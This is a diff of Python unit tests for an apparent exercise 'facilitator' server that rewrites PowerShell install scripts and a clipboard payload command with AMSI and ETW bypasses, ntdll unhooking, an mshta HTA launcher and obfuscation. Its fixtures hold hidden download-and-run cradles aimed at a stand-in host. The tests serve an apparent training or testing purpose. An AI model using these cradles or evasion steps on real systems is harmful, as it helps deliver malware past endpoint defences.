@@ -1,5 +1,7 @@
+import base64
 import os
 from pathlib import Path
+import re
 import tempfile
 import threading
 from urllib.request import urlopen, Request
@@ -12,6 +14,18 @@ from facilitator import prepare, server
 
 
 class FacilitatorTests(unittest.TestCase):
+    def test_launch_diagnostics_have_explicit_run_budget(self):
+        short = server._launch_diagnostics('marker --literal "$value"')
+        self.assertEqual(short['target'], 'windows-run')
+        self.assertTrue(short['within_budget'])
+        self.assertFalse(short['validated'])
+        self.assertEqual(short['command_length'], len('marker --literal "$value"'))
+        self.assertIn('windows-powershell', short['unsupported_targets'])
+
+        long = server._launch_diagnostics('x' * (server.RUN_DIALOG_COMMAND_LIMIT + 1))
+        self.assertFalse(long['within_budget'])
+        self.assertIn('may be truncated', long['message'])
+
     def test_dashboard_serves_theme_and_mascot(self):
         httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
         thread = threading.Thread(target=httpd.serve_forever, daemon=True)
@@ -295,9 +309,10 @@ class FacilitatorTests(unittest.TestCase):
                 'Start-Process $File\n'
             )
             (script_dir / 'install.ps1').write_text(original)
+            saved = dict(server._evasion_flags)
             with patch.object(server, 'ROOT', root), \
-                 patch.object(server, '_difficulty', 'normal'), \
-                 patch.object(server, '_evasion', 'off'):
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
                 httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
                 thread = threading.Thread(target=httpd.serve_forever, daemon=True)
                 thread.start()
@@ -310,6 +325,7 @@ class FacilitatorTests(unittest.TestCase):
                         data = json.load(response)
                     self.assertTrue(data['ok'])
                     self.assertEqual(data['level'], 'standard')
+                    self.assertTrue(data['flags']['amsi'])
                     result = (script_dir / 'install.ps1').read_text()
                     self.assertIn('msiInit', result)
                     self.assertIn('Net.WebClient', result)
@@ -326,7 +342,43 @@ class FacilitatorTests(unittest.TestCase):
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
-                    server._evasion = 'off'
+                    server._evasion_flags = saved
+
+    def test_evasion_replaces_execution_policy_and_adds_tls(self):
+        """Evasion replaces -ExecutionPolicy Bypass with -ep Bypass and adds TLS 1.2."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = (
+                '$Url = "$Base/rmm/alpha/payload.exe"\n'
+                '$File  = "$env:PUBLIC\\payload.exe"\n'
+                'Invoke-WebRequest -Uri $Url -OutFile $File -UseBasicParsing\n'
+                'Start-Process powershell.exe -ArgumentList "-ExecutionPolicy Bypass -File $File"\n'
+            )
+            (script_dir / 'install.ps1').write_text(original)
+            saved = dict(server._evasion_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'level': 'standard'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    result = (script_dir / 'install.ps1').read_text()
+                    self.assertIn('-ep Bypass', result)
+                    self.assertNotIn('-ExecutionPolicy Bypass', result)
+                    self.assertIn('Tls12', result)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved
 
     def test_evasion_full_adds_jitter_and_etw(self):
         """POST /api/evasion level=full adds jitter and ETW patch."""
@@ -336,9 +388,10 @@ class FacilitatorTests(unittest.TestCase):
             script_dir.mkdir(parents=True)
             original = '$Tool = "alpha"\nBeacon "test"\n'
             (script_dir / 'install.ps1').write_text(original)
+            saved = dict(server._evasion_flags)
             with patch.object(server, 'ROOT', root), \
-                 patch.object(server, '_difficulty', 'normal'), \
-                 patch.object(server, '_evasion', 'off'):
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
                 httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
                 thread = threading.Thread(target=httpd.serve_forever, daemon=True)
                 thread.start()
@@ -354,12 +407,11 @@ class FacilitatorTests(unittest.TestCase):
                     self.assertIn('Start-Sleep', result)
                     self.assertIn('PSEtwLogProvider', result)
                     self.assertIn('msiInit', result)
-                    # Body content still present
                     self.assertIn('$Tool = "alpha"', result)
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
-                    server._evasion = 'off'
+                    server._evasion_flags = saved
 
     def test_evasion_plus_difficulty_compose(self):
         """Evasion header stays outside obfuscated blob in extra-hard mode."""
@@ -374,15 +426,15 @@ class FacilitatorTests(unittest.TestCase):
                 'Invoke-WebRequest -Uri $Url -OutFile $File -UseBasicParsing\n'
             )
             (script_dir / 'install.ps1').write_text(original)
+            saved = dict(server._evasion_flags)
             with patch.object(server, 'ROOT', root), \
-                 patch.object(server, '_difficulty', 'normal'), \
-                 patch.object(server, '_evasion', 'off'):
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
                 httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
                 thread = threading.Thread(target=httpd.serve_forever, daemon=True)
                 thread.start()
                 try:
                     base = f'http://127.0.0.1:{httpd.server_port}'
-                    # Set evasion first, then difficulty
                     for route, payload in [
                         ('/api/evasion', {'level': 'standard'}),
                         ('/api/difficulty', {'mode': 'extra-hard'}),
@@ -393,18 +445,540 @@ class FacilitatorTests(unittest.TestCase):
                         with urlopen(req) as response:
                             json.load(response)
                     result = (script_dir / 'install.ps1').read_text()
-                    # AMSI bypass is in plaintext header (not inside the blob)
                     self.assertIn('msiInit', result)
-                    # The blob uses GZip+IEX
                     self.assertIn('GZipStream', result)
                     self.assertIn('Invoke-Expression', result)
-                    # Original source text is NOT visible (it's obfuscated)
                     self.assertNotIn('# Comment', result)
                     self.assertNotIn('Invoke-WebRequest', result)
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
-                    server._evasion = 'off'
+                    server._evasion_flags = saved
+                    server._difficulty = 'normal'
+
+    def test_evasion_modifies_clipboard_cradle(self):
+        """Toggling evasion rewrites the PAYLOAD_COMMAND in the participant index.html."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            (script_dir / 'install.ps1').write_text('$Tool = "alpha"\n')
+            saved = dict(server._evasion_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    # Enable standard evasion (amsi only)
+                    body = json.dumps({'level': 'standard'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    self.assertIn('launch', data)
+                    html = (root / 'index.html').read_text()
+                    # Standard evasion uses -c with inline command
+                    self.assertIn('-c "', html)
+                    self.assertNotIn('iwr ', html)
+                    self.assertIn('msiInit', html)
+                    self.assertIn('Net.WebClient', html)
+                    self.assertIn('test.example.com', html)
+                    # Switch to full — adds ETW patch + cradle obfuscation
+                    body = json.dumps({'level': 'full'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('-c "', html)
+                    self.assertIn('PSEtwLogProvider', html)
+                    self.assertIn('scriptblock', html)
+                    # Revert to off — restores original iwr format
+                    body = json.dumps({'level': 'off'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('iwr ', html)
+                    self.assertNotIn('msiInit', html)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved
+
+    def test_evasion_granular_flags(self):
+        """POST /api/evasion with flags toggles individual techniques."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = '$Tool = "alpha"\nStart-Process $File\n'
+            (script_dir / 'install.ps1').write_text(original)
+            saved = dict(server._evasion_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    # Enable only strings
+                    body = json.dumps({'flags': {'strings': True}}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    self.assertEqual(data['level'], 'custom')
+                    self.assertTrue(data['flags']['strings'])
+                    self.assertFalse(data['flags']['amsi'])
+                    result = (script_dir / 'install.ps1').read_text()
+                    self.assertNotIn('Start-Process', result)
+                    self.assertIn("& ('{0}{1}'-f'Start-Proc','ess')", result)
+                    # Revert
+                    body = json.dumps({'level': 'off'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    self.assertEqual((script_dir / 'install.ps1').read_text(), original)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved
+
+    def test_evasion_cradle_obfuscation(self):
+        """Cradle flag breaks IEX and Net.WebClient patterns in the clipboard command."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            (script_dir / 'install.ps1').write_text('$Tool = "alpha"\n')
+            saved = dict(server._evasion_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    # Enable only cradle obfuscation
+                    body = json.dumps({'flags': {'cradle': True}}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    html = (root / 'index.html').read_text()
+                    # Cradle uses -c with inline obfuscated command
+                    self.assertIn('-c "', html)
+                    self.assertNotIn('IEX(', html)
+                    self.assertIn('test.example.com', html)
+                    self.assertIn('scriptblock', html)
+                    self.assertIn("'Net.Web','Client'", html)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved
+
+    def test_weaponization_unhook_adds_header(self):
+        """POST /api/weaponization unhook=true prepends the ntdll restore routine."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = '$Tool = "alpha"\nBeacon "test"\n'
+            (script_dir / 'install.ps1').write_text(original)
+            saved_ev = dict(server._evasion_flags)
+            saved_wp = dict(server._weapon_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                server._weapon_flags = {'unhook': False, 'mitigation': False, 'lolbin': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'flags': {'unhook': True}}).encode()
+                    req = Request(base + '/api/weaponization', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    self.assertTrue(data['flags']['unhook'])
+                    result = (script_dir / 'install.ps1').read_text()
+                    self.assertIn('Restore-Ntdll', result)
+                    self.assertIn('NtdllPatch', result)
+                    self.assertIn('VirtualProtect', result)
+                    # Body is untouched; header rides on top
+                    self.assertIn('$Tool = "alpha"', result)
+                    # Revert
+                    body = json.dumps({'flags': {'unhook': False}}).encode()
+                    req = Request(base + '/api/weaponization', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    self.assertEqual((script_dir / 'install.ps1').read_text(), original)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved_ev
+                    server._weapon_flags = saved_wp
+
+    def test_weaponization_mitigation_rewrites_launches(self):
+        """POST /api/weaponization mitigation=true rewrites PowerShell child launches."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = (
+                '$Tool = "alpha"\n'
+                'Start-Process \'powershell.exe\' -WindowStyle Hidden -ArgumentList "-File x"\n'
+                'Start-Process powershell.exe -ArgumentList $BArgs -WindowStyle Hidden\n'
+            )
+            (script_dir / 'install.ps1').write_text(original)
+            saved_ev = dict(server._evasion_flags)
+            saved_wp = dict(server._weapon_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                server._weapon_flags = {'unhook': False, 'mitigation': False, 'lolbin': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'flags': {'mitigation': True}}).encode()
+                    req = Request(base + '/api/weaponization', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    result = (script_dir / 'install.ps1').read_text()
+                    # Header carries the protected launcher
+                    self.assertIn('Start-ProtectedProcess', result)
+                    self.assertIn('ProtectedLaunch', result)
+                    self.assertIn('BLOCK_NON_MICROSOFT_BINARIES', result)
+                    # Both launch forms are rewritten (quoted args stay intact)
+                    self.assertIn('Start-ProtectedProcess \'powershell.exe\' "-File x"', result)
+                    self.assertIn("Start-ProtectedProcess 'powershell.exe' $BArgs", result)
+                    self.assertNotIn("Start-Process 'powershell.exe'", result)
+                    self.assertNotIn('Start-Process powershell.exe', result)
+                    # Revert
+                    body = json.dumps({'flags': {'mitigation': False}}).encode()
+                    req = Request(base + '/api/weaponization', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    self.assertEqual((script_dir / 'install.ps1').read_text(), original)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved_ev
+                    server._weapon_flags = saved_wp
+
+    def test_weaponization_lolbin_creates_hta(self):
+        """POST /api/weaponization lolbin=true serves stage1.hta and swaps the cradle to mshta."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            (script_dir / 'install.ps1').write_text('$Tool = "alpha"\n')
+            saved_ev = dict(server._evasion_flags)
+            saved_wp = dict(server._weapon_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                server._weapon_flags = {'unhook': False, 'mitigation': False, 'lolbin': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'flags': {'lolbin': True}}).encode()
+                    req = Request(base + '/api/weaponization', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    # Clipboard command becomes mshta
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('mshta http://test.example.com/ttx/stage1.hta', html)
+                    self.assertNotIn('powershell -w hidden', html)
+                    # stage1.hta is served with a VBScript wrapper
+                    hta = (root / 'stage1.hta').read_text()
+                    self.assertIn('WScript.Shell', hta)
+                    self.assertIn('http://test.example.com/ttx/stage1.ps1', hta)
+                    # Revert — HTA removed, powershell cradle restored
+                    body = json.dumps({'flags': {'lolbin': False}}).encode()
+                    req = Request(base + '/api/weaponization', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('powershell -w hidden', html)
+                    self.assertIn('http://test.example.com/ttx/stage1.ps1', html)
+                    self.assertFalse((root / 'stage1.hta').exists())
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved_ev
+                    server._weapon_flags = saved_wp
+
+    def test_weaponization_header_after_param_block(self):
+        """Weaponization headers are inserted after a leading param() block."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = (
+                'param([string]$Server = "http://x", [int]$Port = 80)\n'
+                '$Tool = "alpha"\n'
+            )
+            (script_dir / 'install.ps1').write_text(original)
+            saved_ev = dict(server._evasion_flags)
+            saved_wp = dict(server._weapon_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                server._weapon_flags = {'unhook': False, 'mitigation': False, 'lolbin': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'flags': {'unhook': True}}).encode()
+                    req = Request(base + '/api/weaponization', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    result = (script_dir / 'install.ps1').read_text()
+                    # param() stays the first statement so binding still works
+                    self.assertTrue(result.startswith('param('))
+                    self.assertIn('Restore-Ntdll', result)
+                    self.assertLess(result.index('param('), result.index('Restore-Ntdll'))
+                    # Revert
+                    body = json.dumps({'flags': {'unhook': False}}).encode()
+                    req = Request(base + '/api/weaponization', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    self.assertEqual((script_dir / 'install.ps1').read_text(), original)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved_ev
+                    server._weapon_flags = saved_wp
+
+    def test_weaponization_rejects_unknown_flags(self):
+        """POST /api/weaponization with an unknown flag returns an error."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            saved_wp = dict(server._weapon_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._weapon_flags = {'unhook': False, 'mitigation': False, 'lolbin': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'flags': {'bogus': True}}).encode()
+                    req = Request(base + '/api/weaponization', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertFalse(data['ok'])
+                    self.assertIn('Unknown', data['error'])
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._weapon_flags = saved_wp
+
+    def test_weaponization_plus_evasion_plus_difficulty_compose(self):
+        """Full evasion + all weaponization + extra-hard difficulty compose safely."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = (
+                '# Comment\n'
+                '$Url = "$Base/rmm/alpha/p.exe"\n'
+                'Invoke-WebRequest -Uri $Url -OutFile $File -UseBasicParsing\n'
+                'Start-Process \'powershell.exe\' -WindowStyle Hidden -ArgumentList "-File x"\n'
+            )
+            (script_dir / 'install.ps1').write_text(original)
+            saved_ev = dict(server._evasion_flags)
+            saved_wp = dict(server._weapon_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                server._weapon_flags = {'unhook': False, 'mitigation': False, 'lolbin': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    for route, payload in [
+                        ('/api/evasion', {'level': 'full'}),
+                        ('/api/weaponization', {'flags': {'unhook': True, 'mitigation': True, 'lolbin': True}}),
+                        ('/api/difficulty', {'mode': 'extra-hard'}),
+                    ]:
+                        body = json.dumps(payload).encode()
+                        req = Request(base + route, data=body,
+                                      headers={'Content-Type': 'application/json'})
+                        with urlopen(req) as response:
+                            data = json.load(response)
+                        self.assertTrue(data['ok'])
+                    result = (script_dir / 'install.ps1').read_text()
+                    # Weaponization + evasion headers stay outside the obfuscated blob
+                    self.assertIn('Restore-Ntdll', result)
+                    self.assertIn('Start-ProtectedProcess', result)
+                    self.assertIn('msiInit', result)
+                    self.assertIn('GZipStream', result)
+                    self.assertIn('Invoke-Expression', result)
+                    self.assertLess(result.index('Restore-Ntdll'), result.index('GZipStream'))
+                    self.assertNotIn('# Comment', result)
+                    self.assertNotIn('Invoke-WebRequest', result)
+                    # LOLBin cradle active with obfuscated contents inside the HTA
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('mshta http://test.example.com/ttx/stage1.hta', html)
+                    hta = (root / 'stage1.hta').read_text()
+                    self.assertIn('http://test.example.com/ttx/stage1.ps1', hta)
+                    self.assertIn('scriptblock', hta)
+                    self.assertIn('msiInit', hta)
+                    # Revert everything — originals restored byte-for-byte
+                    for route, payload in [
+                        ('/api/evasion', {'level': 'off'}),
+                        ('/api/weaponization', {'flags': {'unhook': False, 'mitigation': False, 'lolbin': False}}),
+                        ('/api/difficulty', {'mode': 'normal'}),
+                    ]:
+                        body = json.dumps(payload).encode()
+                        req = Request(base + route, data=body,
+                                      headers={'Content-Type': 'application/json'})
+                        with urlopen(req) as response:
+                            json.load(response)
+                    self.assertEqual((script_dir / 'install.ps1').read_text(), original)
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('iwr http://test.example.com/ttx/stage1.ps1', html)
+                    self.assertFalse((root / 'stage1.hta').exists())
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved_ev
+                    server._weapon_flags = saved_wp
+                    server._difficulty = 'normal'
+
+    def test_cradle_with_partial_evasion_and_weapon(self):
+        """Cradle + body transforms compose with amsi+cradle+strings+unhook+mitigation (no ETW, no LOLBin)."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = (
+                '$Url = "$Base/rmm/alpha/p.exe"\n'
+                'Invoke-WebRequest -Uri $Url -OutFile $File -UseBasicParsing\n'
+                'Start-Process \'powershell.exe\' -WindowStyle Hidden -ArgumentList "-File x"\n'
+            )
+            (script_dir / 'install.ps1').write_text(original)
+            saved_ev = dict(server._evasion_flags)
+            saved_wp = dict(server._weapon_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                server._weapon_flags = {'unhook': False, 'mitigation': False, 'lolbin': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base_url = f'http://127.0.0.1:{httpd.server_port}'
+                    for route, payload in [
+                        ('/api/difficulty', {'mode': 'extra-hard'}),
+                        ('/api/evasion', {'flags': {'amsi': True, 'cradle': True, 'strings': True}}),
+                        ('/api/weaponization', {'flags': {'unhook': True, 'mitigation': True}}),
+                    ]:
+                        body = json.dumps(payload).encode()
+                        req = Request(base_url + route, data=body,
+                                      headers={'Content-Type': 'application/json'})
+                        with urlopen(req) as response:
+                            data = json.load(response)
+                        self.assertTrue(data['ok'])
+
+                    # Cradle should use -c with inline command (not -enc)
+                    html = (root / 'index.html').read_text()
+                    m = re.search(r'let PAYLOAD_COMMAND = `([^`]+)`;', html)
+                    self.assertIsNotNone(m, "PAYLOAD_COMMAND not found in index.html")
+                    payload_cmd = m.group(1)
+                    launch = server._launch_diagnostics(payload_cmd)
+                    self.assertFalse(launch['within_budget'])
+                    self.assertGreater(launch['command_length'], launch['command_limit'])
+                    self.assertIn('-c "', payload_cmd)
+                    self.assertNotIn('mshta', payload_cmd)
+                    self.assertNotIn('-enc ', payload_cmd)
+                    # Verify cradle contents inline
+                    self.assertIn('msiInit', payload_cmd)
+                    self.assertIn('Tls12', payload_cmd)
+                    self.assertIn('scriptblock', payload_cmd)
+                    self.assertIn('http://test.example.com/ttx/stage1.ps1', payload_cmd)
+
+                    # Script body is compressed (extra-hard), verify via decompression
+                    result = (script_dir / 'install.ps1').read_text()
+                    # Headers stay outside the compressed blob
+                    self.assertIn('Restore-Ntdll', result)
+                    self.assertIn('Start-ProtectedProcess', result)
+                    self.assertIn('GZipStream', result)
+                    # Extract and decompress the base64 blob
+                    b64_chunks = re.findall(r"\+='([^']+)'", result)
+                    import gzip
+                    blob = base64.b64decode(''.join(b64_chunks))
+                    body = gzip.decompress(blob).decode('utf-8')
+                    # Should use variable method invocation, not broken .(format)(args)
+                    self.assertIn('$_wc.$_df(', body)
+                    self.assertNotIn(").('", body)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved_ev
+                    server._weapon_flags = saved_wp
                     server._difficulty = 'normal'
 
     def test_cors_preflight(self):
